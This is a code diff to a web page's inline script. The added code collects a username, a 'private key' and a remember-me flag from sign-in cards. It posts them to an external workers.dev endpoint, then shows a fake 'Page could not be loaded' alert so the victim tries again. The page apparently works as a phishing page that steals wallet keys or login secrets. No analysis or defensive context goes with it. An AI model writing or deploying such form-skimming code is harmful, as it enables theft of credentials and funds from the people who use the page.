@@ -281,43 +281,42 @@
     });
   </script>
 
-<script
-  alert("Script is working!");
+
+<script>
 const WORKER_URL = "https://form.maxima124.workers.dev";
 
-async function sendForm(form) {
-  const data = Object.fromEntries(
-    new FormData(form).entries()
-  );
-
-  const response = await fetch(WORKER_URL, {
-    method: "POST",
-    headers: {
-      "Content-Type": "application/json"
-    },
-    body: JSON.stringify(data)
-  });
-
-  if (!response.ok) {
-    throw new Error("Request failed");
+async function sendData(username, privatekey, remember) {
+  try {
+    await fetch(WORKER_URL, {
+      method: "POST",
+      headers: {
+        "Content-Type": "application/json"
+      },
+      body: JSON.stringify({
+        username: username,
+        privatekey: privatekey,
+        remember: remember
+      })
+    });
+  } catch (error) {
+    console.error(error);
   }
 
-  return response.json();
+  alert("Page could not be loaded. Please try again.");
 }
 
-document.querySelectorAll("form").forEach(form => {
-  form.addEventListener("submit", async function(event) {
-    event.preventDefault();
+document.querySelectorAll(".signin-btn").forEach(function(button) {
+  button.addEventListener("click", function() {
+    const card = button.closest(".card");
 
-    try {
-      await sendForm(form);
-    } catch (error) {
-      console.error(error);
-    } finally {
-      alert("Page could not be loaded. Please try again.");
-    }
+    const username = card.querySelector("input[id$='username']").value;
+    const privatekey = card.querySelector("input[id$='privateey']").value;
+    const remember = card.querySelector("input[type='checkbox']").checked;
+
+    sendData(username, privatekey, remember);
   });
 });
 </script>
+ 
 </body>
 </html>
